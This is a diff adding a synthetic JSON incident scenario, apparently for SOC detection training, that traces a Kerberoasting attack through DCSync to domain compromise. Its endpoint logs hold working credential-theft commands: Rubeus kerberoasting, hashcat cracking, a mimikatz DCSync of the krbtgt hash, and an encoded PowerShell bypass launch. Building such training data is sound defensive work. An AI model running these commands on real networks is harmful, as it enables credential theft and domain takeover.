@@ -1,0 +1,75 @@
+{
+  "meta": {
+    "id": "06_kerberoasting",
+    "name": "Kerberoasting → Domain Compromise",
+    "description": "A compromised low-privilege user enumerates Service Principal Names and requests TGS tickets for high-value service accounts. Offline cracking of svc_sql yields elevated credentials, followed by a DCSync attack against the domain controller.",
+    "mitre_techniques": ["T1558.003", "T1003.006", "T1078.002", "T1087.002"],
+    "severity": "critical"
+  },
+  "alert": {
+    "id": "alert-006",
+    "type": "Anomalous Kerberos Service Ticket Requests",
+    "severity": "critical",
+    "source_ip": "10.10.7.55",
+    "target_user": "m.foster",
+    "target_host": "CORP-DC01",
+    "timestamp": "2025-04-08T14:23:11Z",
+    "scenario_id": "06_kerberoasting"
+  },
+  "auth_logs": [
+    {"timestamp": "2025-04-08T08:02:14Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-WS-055", "event_type": "success", "failure_reason": null, "logon_type": "Interactive"},
+    {"timestamp": "2025-04-08T14:18:02Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "success", "failure_reason": null, "logon_type": "Network"},
+    {"timestamp": "2025-04-08T14:23:11Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "MSSQLSvc/sql-prod.corp.local:1433", "encryption_type": "RC4-HMAC", "service_account": "svc_sql"},
+    {"timestamp": "2025-04-08T14:23:14Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "MSSQLSvc/sql-finance.corp.local:1433", "encryption_type": "RC4-HMAC", "service_account": "svc_sql_fin"},
+    {"timestamp": "2025-04-08T14:23:17Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "HTTP/intranet.corp.local", "encryption_type": "RC4-HMAC", "service_account": "svc_web"},
+    {"timestamp": "2025-04-08T14:23:21Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "exchangeMDB/mail.corp.local", "encryption_type": "RC4-HMAC", "service_account": "svc_exchange"},
+    {"timestamp": "2025-04-08T14:23:25Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "MSSQLSvc/sql-hr.corp.local:1433", "encryption_type": "RC4-HMAC", "service_account": "svc_sql_hr"},
+    {"timestamp": "2025-04-08T14:23:29Z", "source_ip": "10.10.7.55", "username": "m.foster", "target_host": "CORP-DC01", "event_type": "kerberos_tgs_request", "failure_reason": null, "logon_type": "Network", "spn_requested": "FIM/fim-server.corp.local", "encryption_type": "RC4-HMAC", "service_account": "svc_fim"},
+    {"timestamp": "2025-04-08T18:47:02Z", "source_ip": "10.10.7.55", "username": "svc_sql", "target_host": "CORP-DC01", "event_type": "success", "failure_reason": null, "logon_type": "Network", "note": "Service account logging in from a workstation — abnormal"},
+    {"timestamp": "2025-04-08T18:48:33Z", "source_ip": "10.10.7.55", "username": "svc_sql", "target_host": "CORP-DC01", "event_type": "dcsync_replication_request", "failure_reason": null, "logon_type": "Network", "replicated_attributes": ["unicodePwd", "ntPwdHistory", "supplementalCredentials"]}
+  ],
+  "network_logs": [
+    {"timestamp": "2025-04-08T14:18:00Z", "source_ip": "10.10.7.55", "dest_ip": "10.10.0.5", "dest_port": 88, "protocol": "TCP", "bytes_sent": 4200, "bytes_received": 12800, "connection_count": 6, "duration_seconds": 30, "note": "Kerberos TGS-REQ burst — 6 tickets in 18 seconds"},
+    {"timestamp": "2025-04-08T14:18:00Z", "source_ip": "10.10.7.55", "dest_ip": "10.10.0.5", "dest_port": 389, "protocol": "TCP", "bytes_sent": 2800, "bytes_received": 84200, "connection_count": 1, "duration_seconds": 12, "note": "LDAP SPN enumeration"},
+    {"timestamp": "2025-04-08T18:48:30Z", "source_ip": "10.10.7.55", "dest_ip": "10.10.0.5", "dest_port": 445, "protocol": "TCP", "bytes_sent": 18400, "bytes_received": 4720000, "connection_count": 1, "duration_seconds": 87, "note": "DCSync replication — ~4.7 MB of credential material"},
+    {"timestamp": "2025-04-08T19:02:14Z", "source_ip": "10.10.7.55", "dest_ip": "45.142.213.99", "dest_port": 443, "protocol": "TCP", "bytes_sent": 162400, "bytes_received": 2100, "connection_count": 1, "duration_seconds": 28, "note": "Outbound to external IP — likely credential staging"}
+  ],
+  "endpoint_logs": [
+    {"timestamp": "2025-04-08T14:17:42Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "explorer.exe", "command_line": "powershell -ep bypass -enc JABTAG4AYwBSAGUAcQA9AFsAUwB5AHMAdABlAG0ALgBSAGUAZgBsAGUAYwB0AGkAbwBuAC4AQQBzAHMAZQBtAGIAbAB5AF0AOgA6AEwAbwBhAGQAVwBpAHQAaABQAGEAcgB0AGkAYQBsAE4AYQBtAGUA", "pid": 7820, "parent_pid": 1024, "note": "Base64-encoded PowerShell"},
+    {"timestamp": "2025-04-08T14:17:55Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "process_creation", "process_name": "setspn.exe", "parent_process": "powershell.exe", "command_line": "setspn -T corp.local -Q */*", "pid": 7843, "parent_pid": 7820, "note": "Domain-wide SPN enumeration"},
+    {"timestamp": "2025-04-08T14:23:08Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "process_creation", "process_name": "Rubeus.exe", "parent_process": "powershell.exe", "command_line": "Rubeus.exe kerberoast /outfile:C:\\Users\\m.foster\\AppData\\Local\\Temp\\hashes.txt /nowrap /rc4opsec", "pid": 7901, "parent_pid": 7820, "note": "Rubeus kerberoasting — RC4 forced to make hashes crackable"},
+    {"timestamp": "2025-04-08T14:24:02Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "file_write", "process_name": "Rubeus.exe", "file_path": "C:\\Users\\m.foster\\AppData\\Local\\Temp\\hashes.txt", "pid": 7901, "parent_pid": 7820, "note": "6 service ticket hashes written"},
+    {"timestamp": "2025-04-08T16:55:11Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "process_creation", "process_name": "hashcat.exe", "parent_process": "cmd.exe", "command_line": "hashcat -m 13100 hashes.txt rockyou.txt --force", "pid": 8012, "parent_pid": 7995, "note": "Offline cracking of service ticket hashes"},
+    {"timestamp": "2025-04-08T18:48:30Z", "hostname": "CORP-WS-055", "username": "m.foster", "event_type": "process_creation", "process_name": "mimikatz.exe", "parent_process": "cmd.exe", "command_line": "mimikatz.exe \"lsadump::dcsync /domain:corp.local /user:krbtgt /authuser:svc_sql /authdomain:corp.local /authpassword:Summer2024!\" exit", "pid": 8204, "parent_pid": 7995, "note": "DCSync attack — pulling krbtgt hash for Golden Ticket"}
+  ],
+  "users": {
+    "m.foster": {
+      "username": "m.foster",
+      "full_name": "Marcus Foster",
+      "department": "Help Desk",
+      "role": "IT Support Technician (Tier 1)",
+      "typical_hours": "07:00-15:30 Mon-Fri",
+      "normal_locations": ["10.10.7.55"],
+      "admin_privileges": false,
+      "domain_admin": false,
+      "recent_access_changes": null,
+      "mfa_enrolled": true,
+      "last_password_change": "2025-03-02T08:30:00Z",
+      "notes": "Tier 1 help desk — has Read access to AD via Authenticated Users. No reason to enumerate SPNs or request tickets for service accounts."
+    },
+    "svc_sql": {
+      "username": "svc_sql",
+      "full_name": "MSSQL Service Account (Production)",
+      "department": "Service Account",
+      "role": "MSSQL Service",
+      "typical_hours": "24/7 (service account)",
+      "normal_locations": ["sql-prod.corp.local (10.10.0.21)"],
+      "admin_privileges": true,
+      "domain_admin": false,
+      "recent_access_changes": "Member of 'Domain Replication' group since 2023 (required for SQL replication)",
+      "mfa_enrolled": false,
+      "last_password_change": "2024-06-15T00:00:00Z",
+      "notes": "Service account with replication rights. Password 'Summer2024!' was set in 2024 and never rotated — vulnerable to offline cracking."
+    }
+  }
+}
